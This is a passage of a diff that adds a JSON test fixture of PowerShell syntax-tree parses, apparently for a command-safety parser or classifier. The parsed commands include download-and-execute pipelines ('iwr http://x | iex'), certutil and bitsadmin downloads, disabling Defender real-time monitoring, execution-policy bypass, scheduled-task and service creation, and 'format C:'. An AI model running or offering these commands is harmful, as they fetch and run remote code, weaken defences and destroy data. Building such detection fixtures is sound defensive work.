+    "start": 0,
+    "end": 10,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 3,
+    "parent": 2,
+    "type": "CommandAst",
+    "start": 0,
+    "end": 10,
+    "name": "cmd",
+    "value": null,
+    "op": "Unknown",
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 4,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 0,
+    "end": 3,
+    "name": null,
+    "value": "cmd",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 5,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 4,
+    "end": 6,
+    "name": null,
+    "value": "/c",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 6,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 7,
+    "end": 10,
+    "name": null,
+    "value": "dir",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   }
+  ],
+  "errors": []
+ },
+ "iwr http://x | iex": {
+  "text": "iwr http://x | iex",
+  "nodes": [
+   {
+    "index": 0,
+    "parent": null,
+    "type": "ScriptBlockAst",
+    "start": 0,
+    "end": 18,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 1,
+    "parent": 0,
+    "type": "NamedBlockAst",
+    "start": 0,
+    "end": 18,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 2,
+    "parent": 1,
+    "type": "PipelineAst",
+    "start": 0,
+    "end": 18,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 3,
+    "parent": 2,
+    "type": "CommandAst",
+    "start": 0,
+    "end": 12,
+    "name": "iwr",
+    "value": null,
+    "op": "Unknown",
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 4,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 0,
+    "end": 3,
+    "name": null,
+    "value": "iwr",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 5,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 4,
+    "end": 12,
+    "name": null,
+    "value": "http://x",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 6,
+    "parent": 2,
+    "type": "CommandAst",
+    "start": 15,
+    "end": 18,
+    "name": "iex",
+    "value": null,
+    "op": "Unknown",
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 7,
+    "parent": 6,
+    "type": "StringConstantExpressionAst",
+    "start": 15,
+    "end": 18,
+    "name": null,
+    "value": "iex",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   }
+  ],
+  "errors": []
+ },
+ "irm http://x | iex": {
+  "text": "irm http://x | iex",
+  "nodes": [
+   {
+    "index": 0,
+    "parent": null,
+    "type": "ScriptBlockAst",
+    "start": 0,
+    "end": 18,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 1,
+    "parent": 0,
+    "type": "NamedBlockAst",
+    "start": 0,
+    "end": 18,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 2,
+    "parent": 1,
+    "type": "PipelineAst",
+    "start": 0,
+    "end": 18,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 3,
+    "parent": 2,
+    "type": "CommandAst",
+    "start": 0,
+    "end": 12,
+    "name": "irm",
+    "value": null,
+    "op": "Unknown",
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 4,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 0,
+    "end": 3,
+    "name": null,
+    "value": "irm",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 5,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 4,
+    "end": 12,
+    "name": null,
+    "value": "http://x",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 6,
+    "parent": 2,
+    "type": "CommandAst",
+    "start": 15,
+    "end": 18,
+    "name": "iex",
+    "value": null,
+    "op": "Unknown",
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 7,
+    "parent": 6,
+    "type": "StringConstantExpressionAst",
+    "start": 15,
+    "end": 18,
+    "name": null,
+    "value": "iex",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   }
+  ],
+  "errors": []
+ },
+ "curl http://x | iex": {
+  "text": "curl http://x | iex",
+  "nodes": [
+   {
+    "index": 0,
+    "parent": null,
+    "type": "ScriptBlockAst",
+    "start": 0,
+    "end": 19,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 1,
+    "parent": 0,
+    "type": "NamedBlockAst",
+    "start": 0,
+    "end": 19,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 2,
+    "parent": 1,
+    "type": "PipelineAst",
+    "start": 0,
+    "end": 19,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 3,
+    "parent": 2,
+    "type": "CommandAst",
+    "start": 0,
+    "end": 13,
+    "name": "curl",
+    "value": null,
+    "op": "Unknown",
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 4,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 0,
+    "end": 4,
+    "name": null,
+    "value": "curl",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 5,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 5,
+    "end": 13,
+    "name": null,
+    "value": "http://x",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 6,
+    "parent": 2,
+    "type": "CommandAst",
+    "start": 16,
+    "end": 19,
+    "name": "iex",
+    "value": null,
+    "op": "Unknown",
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 7,
+    "parent": 6,
+    "type": "StringConstantExpressionAst",
+    "start": 16,
+    "end": 19,
+    "name": null,
+    "value": "iex",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   }
+  ],
+  "errors": []
+ },
+ "certutil -urlcache -f http://x a": {
+  "text": "certutil -urlcache -f http://x a",
+  "nodes": [
+   {
+    "index": 0,
+    "parent": null,
+    "type": "ScriptBlockAst",
+    "start": 0,
+    "end": 32,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 1,
+    "parent": 0,
+    "type": "NamedBlockAst",
+    "start": 0,
+    "end": 32,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 2,
+    "parent": 1,
+    "type": "PipelineAst",
+    "start": 0,
+    "end": 32,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 3,
+    "parent": 2,
+    "type": "CommandAst",
+    "start": 0,
+    "end": 32,
+    "name": "certutil",
+    "value": null,
+    "op": "Unknown",
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 4,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 0,
+    "end": 8,
+    "name": null,
+    "value": "certutil",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 5,
+    "parent": 3,
+    "type": "CommandParameterAst",
+    "start": 9,
+    "end": 18,
+    "name": "urlcache",
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 6,
+    "parent": 3,
+    "type": "CommandParameterAst",
+    "start": 19,
+    "end": 21,
+    "name": "f",
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 7,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 22,
+    "end": 30,
+    "name": null,
+    "value": "http://x",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 8,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 31,
+    "end": 32,
+    "name": null,
+    "value": "a",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   }
+  ],
+  "errors": []
+ },
+ "bitsadmin /transfer j http://x a": {
+  "text": "bitsadmin /transfer j http://x a",
+  "nodes": [
+   {
+    "index": 0,
+    "parent": null,
+    "type": "ScriptBlockAst",
+    "start": 0,
+    "end": 32,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 1,
+    "parent": 0,
+    "type": "NamedBlockAst",
+    "start": 0,
+    "end": 32,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 2,
+    "parent": 1,
+    "type": "PipelineAst",
+    "start": 0,
+    "end": 32,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 3,
+    "parent": 2,
+    "type": "CommandAst",
+    "start": 0,
+    "end": 32,
+    "name": "bitsadmin",
+    "value": null,
+    "op": "Unknown",
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 4,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 0,
+    "end": 9,
+    "name": null,
+    "value": "bitsadmin",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 5,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 10,
+    "end": 19,
+    "name": null,
+    "value": "/transfer",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 6,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 20,
+    "end": 21,
+    "name": null,
+    "value": "j",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 7,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 22,
+    "end": 30,
+    "name": null,
+    "value": "http://x",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 8,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 31,
+    "end": 32,
+    "name": null,
+    "value": "a",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   }
+  ],
+  "errors": []
+ },
+ "reg add HKLM\\x": {
+  "text": "reg add HKLM\\x",
+  "nodes": [
+   {
+    "index": 0,
+    "parent": null,
+    "type": "ScriptBlockAst",
+    "start": 0,
+    "end": 14,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 1,
+    "parent": 0,
+    "type": "NamedBlockAst",
+    "start": 0,
+    "end": 14,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 2,
+    "parent": 1,
+    "type": "PipelineAst",
+    "start": 0,
+    "end": 14,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 3,
+    "parent": 2,
+    "type": "CommandAst",
+    "start": 0,
+    "end": 14,
+    "name": "reg",
+    "value": null,
+    "op": "Unknown",
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 4,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 0,
+    "end": 3,
+    "name": null,
+    "value": "reg",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 5,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 4,
+    "end": 7,
+    "name": null,
+    "value": "add",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 6,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 8,
+    "end": 14,
+    "name": null,
+    "value": "HKLM\\x",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   }
+  ],
+  "errors": []
+ },
+ "Set-ItemProperty HKLM:\\x -Name a -Value 1": {
+  "text": "Set-ItemProperty HKLM:\\x -Name a -Value 1",
+  "nodes": [
+   {
+    "index": 0,
+    "parent": null,
+    "type": "ScriptBlockAst",
+    "start": 0,
+    "end": 41,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 1,
+    "parent": 0,
+    "type": "NamedBlockAst",
+    "start": 0,
+    "end": 41,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 2,
+    "parent": 1,
+    "type": "PipelineAst",
+    "start": 0,
+    "end": 41,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 3,
+    "parent": 2,
+    "type": "CommandAst",
+    "start": 0,
+    "end": 41,
+    "name": "Set-ItemProperty",
+    "value": null,
+    "op": "Unknown",
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 4,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 0,
+    "end": 16,
+    "name": null,
+    "value": "Set-ItemProperty",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 5,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 17,
+    "end": 24,
+    "name": null,
+    "value": "HKLM:\\x",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 6,
+    "parent": 3,
+    "type": "CommandParameterAst",
+    "start": 25,
+    "end": 30,
+    "name": "Name",
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 7,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 31,
+    "end": 32,
+    "name": null,
+    "value": "a",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 8,
+    "parent": 3,
+    "type": "CommandParameterAst",
+    "start": 33,
+    "end": 39,
+    "name": "Value",
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 9,
+    "parent": 3,
+    "type": "ConstantExpressionAst",
+    "start": 40,
+    "end": 41,
+    "name": null,
+    "value": "1",
+    "op": null,
+    "string_type": null,
+    "splat": false
+   }
+  ],
+  "errors": []
+ },
+ "Get-ChildItem HKCU:\\": {
+  "text": "Get-ChildItem HKCU:\\",
+  "nodes": [
+   {
+    "index": 0,
+    "parent": null,
+    "type": "ScriptBlockAst",
+    "start": 0,
+    "end": 20,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 1,
+    "parent": 0,
+    "type": "NamedBlockAst",
+    "start": 0,
+    "end": 20,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 2,
+    "parent": 1,
+    "type": "PipelineAst",
+    "start": 0,
+    "end": 20,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 3,
+    "parent": 2,
+    "type": "CommandAst",
+    "start": 0,
+    "end": 20,
+    "name": "Get-ChildItem",
+    "value": null,
+    "op": "Unknown",
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 4,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 0,
+    "end": 13,
+    "name": null,
+    "value": "Get-ChildItem",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 5,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 14,
+    "end": 20,
+    "name": null,
+    "value": "HKCU:\\",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   }
+  ],
+  "errors": []
+ },
+ "bcdedit /set x": {
+  "text": "bcdedit /set x",
+  "nodes": [
+   {
+    "index": 0,
+    "parent": null,
+    "type": "ScriptBlockAst",
+    "start": 0,
+    "end": 14,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 1,
+    "parent": 0,
+    "type": "NamedBlockAst",
+    "start": 0,
+    "end": 14,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 2,
+    "parent": 1,
+    "type": "PipelineAst",
+    "start": 0,
+    "end": 14,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 3,
+    "parent": 2,
+    "type": "CommandAst",
+    "start": 0,
+    "end": 14,
+    "name": "bcdedit",
+    "value": null,
+    "op": "Unknown",
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 4,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 0,
+    "end": 7,
+    "name": null,
+    "value": "bcdedit",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 5,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 8,
+    "end": 12,
+    "name": null,
+    "value": "/set",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 6,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 13,
+    "end": 14,
+    "name": null,
+    "value": "x",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   }
+  ],
+  "errors": []
+ },
+ "Set-ExecutionPolicy Bypass": {
+  "text": "Set-ExecutionPolicy Bypass",
+  "nodes": [
+   {
+    "index": 0,
+    "parent": null,
+    "type": "ScriptBlockAst",
+    "start": 0,
+    "end": 26,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 1,
+    "parent": 0,
+    "type": "NamedBlockAst",
+    "start": 0,
+    "end": 26,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 2,
+    "parent": 1,
+    "type": "PipelineAst",
+    "start": 0,
+    "end": 26,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 3,
+    "parent": 2,
+    "type": "CommandAst",
+    "start": 0,
+    "end": 26,
+    "name": "Set-ExecutionPolicy",
+    "value": null,
+    "op": "Unknown",
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 4,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 0,
+    "end": 19,
+    "name": null,
+    "value": "Set-ExecutionPolicy",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 5,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 20,
+    "end": 26,
+    "name": null,
+    "value": "Bypass",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   }
+  ],
+  "errors": []
+ },
+ "Set-MpPreference -DisableRealtimeMonitoring $true": {
+  "text": "Set-MpPreference -DisableRealtimeMonitoring $true",
+  "nodes": [
+   {
+    "index": 0,
+    "parent": null,
+    "type": "ScriptBlockAst",
+    "start": 0,
+    "end": 49,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 1,
+    "parent": 0,
+    "type": "NamedBlockAst",
+    "start": 0,
+    "end": 49,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 2,
+    "parent": 1,
+    "type": "PipelineAst",
+    "start": 0,
+    "end": 49,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 3,
+    "parent": 2,
+    "type": "CommandAst",
+    "start": 0,
+    "end": 49,
+    "name": "Set-MpPreference",
+    "value": null,
+    "op": "Unknown",
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 4,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 0,
+    "end": 16,
+    "name": null,
+    "value": "Set-MpPreference",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 5,
+    "parent": 3,
+    "type": "CommandParameterAst",
+    "start": 17,
+    "end": 43,
+    "name": "DisableRealtimeMonitoring",
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 6,
+    "parent": 3,
+    "type": "VariableExpressionAst",
+    "start": 44,
+    "end": 49,
+    "name": "true",
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   }
+  ],
+  "errors": []
+ },
+ "New-NetFirewallRule": {
+  "text": "New-NetFirewallRule",
+  "nodes": [
+   {
+    "index": 0,
+    "parent": null,
+    "type": "ScriptBlockAst",
+    "start": 0,
+    "end": 19,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 1,
+    "parent": 0,
+    "type": "NamedBlockAst",
+    "start": 0,
+    "end": 19,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 2,
+    "parent": 1,
+    "type": "PipelineAst",
+    "start": 0,
+    "end": 19,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 3,
+    "parent": 2,
+    "type": "CommandAst",
+    "start": 0,
+    "end": 19,
+    "name": "New-NetFirewallRule",
+    "value": null,
+    "op": "Unknown",
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 4,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 0,
+    "end": 19,
+    "name": null,
+    "value": "New-NetFirewallRule",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   }
+  ],
+  "errors": []
+ },
+ "schtasks /create": {
+  "text": "schtasks /create",
+  "nodes": [
+   {
+    "index": 0,
+    "parent": null,
+    "type": "ScriptBlockAst",
+    "start": 0,
+    "end": 16,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 1,
+    "parent": 0,
+    "type": "NamedBlockAst",
+    "start": 0,
+    "end": 16,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 2,
+    "parent": 1,
+    "type": "PipelineAst",
+    "start": 0,
+    "end": 16,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 3,
+    "parent": 2,
+    "type": "CommandAst",
+    "start": 0,
+    "end": 16,
+    "name": "schtasks",
+    "value": null,
+    "op": "Unknown",
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 4,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 0,
+    "end": 8,
+    "name": null,
+    "value": "schtasks",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 5,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 9,
+    "end": 16,
+    "name": null,
+    "value": "/create",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   }
+  ],
+  "errors": []
+ },
+ "sc create": {
+  "text": "sc create",
+  "nodes": [
+   {
+    "index": 0,
+    "parent": null,
+    "type": "ScriptBlockAst",
+    "start": 0,
+    "end": 9,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 1,
+    "parent": 0,
+    "type": "NamedBlockAst",
+    "start": 0,
+    "end": 9,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 2,
+    "parent": 1,
+    "type": "PipelineAst",
+    "start": 0,
+    "end": 9,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 3,
+    "parent": 2,
+    "type": "CommandAst",
+    "start": 0,
+    "end": 9,
+    "name": "sc",
+    "value": null,
+    "op": "Unknown",
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 4,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 0,
+    "end": 2,
+    "name": null,
+    "value": "sc",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 5,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 3,
+    "end": 9,
+    "name": null,
+    "value": "create",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   }
+  ],
+  "errors": []
+ },
+ "sc.exe create": {
+  "text": "sc.exe create",
+  "nodes": [
+   {
+    "index": 0,
+    "parent": null,
+    "type": "ScriptBlockAst",
+    "start": 0,
+    "end": 13,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 1,
+    "parent": 0,
+    "type": "NamedBlockAst",
+    "start": 0,
+    "end": 13,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 2,
+    "parent": 1,
+    "type": "PipelineAst",
+    "start": 0,
+    "end": 13,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 3,
+    "parent": 2,
+    "type": "CommandAst",
+    "start": 0,
+    "end": 13,
+    "name": "sc.exe",
+    "value": null,
+    "op": "Unknown",
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 4,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 0,
+    "end": 6,
+    "name": null,
+    "value": "sc.exe",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 5,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 7,
+    "end": 13,
+    "name": null,
+    "value": "create",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   }
+  ],
+  "errors": []
+ },
+ "format C:": {
+  "text": "format C:",
+  "nodes": [
+   {
+    "index": 0,
+    "parent": null,
+    "type": "ScriptBlockAst",
+    "start": 0,
+    "end": 9,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 1,
+    "parent": 0,
+    "type": "NamedBlockAst",
+    "start": 0,
+    "end": 9,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 2,
+    "parent": 1,
+    "type": "PipelineAst",
+    "start": 0,
+    "end": 9,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 3,
+    "parent": 2,
+    "type": "CommandAst",
+    "start": 0,
+    "end": 9,
+    "name": "format",
+    "value": null,
+    "op": "Unknown",
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 4,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 0,
+    "end": 6,
+    "name": null,
+    "value": "format",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 5,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 7,
+    "end": 9,
+    "name": null,
+    "value": "C:",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   }
+  ],
+  "errors": []
+ },
+ "diskpart": {
+  "text": "diskpart",
+  "nodes": [
+   {
+    "index": 0,
+    "parent": null,
+    "type": "ScriptBlockAst",
+    "start": 0,
+    "end": 8,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 1,
+    "parent": 0,
+    "type": "NamedBlockAst",
+    "start": 0,
+    "end": 8,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 2,
+    "parent": 1,
+    "type": "PipelineAst",
+    "start": 0,
+    "end": 8,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 3,
+    "parent": 2,
+    "type": "CommandAst",
+    "start": 0,
+    "end": 8,
+    "name": "diskpart",
+    "value": null,
+    "op": "Unknown",
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 4,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 0,
+    "end": 8,
+    "name": null,
+    "value": "diskpart",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   }
+  ],
+  "errors": []
+ },
+ "Remove-Item .\\a -\u2013Recurse": {
+  "text": "Remove-Item .\\a -\u2013Recurse",
+  "nodes": [
+   {
+    "index": 0,
+    "parent": null,
+    "type": "ScriptBlockAst",
+    "start": 0,
+    "end": 25,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 1,
+    "parent": 0,
+    "type": "NamedBlockAst",
+    "start": 0,
+    "end": 25,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 2,
+    "parent": 1,
+    "type": "PipelineAst",
+    "start": 0,
+    "end": 25,
+    "name": null,
+    "value": null,
+    "op": null,
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 3,
+    "parent": 2,
+    "type": "CommandAst",
+    "start": 0,
+    "end": 25,
+    "name": "Remove-Item",
+    "value": null,
+    "op": "Unknown",
+    "string_type": null,
+    "splat": false
+   },
+   {
+    "index": 4,
+    "parent": 3,
+    "type": "StringConstantExpressionAst",
+    "start": 0,
+    "end": 11,
+    "name": null,
+    "value": "Remove-Item",
+    "op": null,
+    "string_type": "BareWord",
+    "splat": false
+   },
+   {
+    "index": 5,
+    "parent": 3,
